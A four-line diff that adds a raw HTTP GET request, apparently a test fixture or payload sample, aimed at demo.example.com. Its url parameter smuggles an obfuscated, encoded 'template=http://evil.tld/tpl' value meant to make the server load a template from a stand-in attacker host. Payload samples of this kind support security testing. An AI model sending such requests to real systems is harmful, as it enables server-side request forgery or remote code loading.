@@ -1,0 +1,4 @@
+GET /a?url=/*x*/template%3Dhttp://evil.tld/tpl HTTP/1.1
+Host: demo.example.com
+Connection: close
+
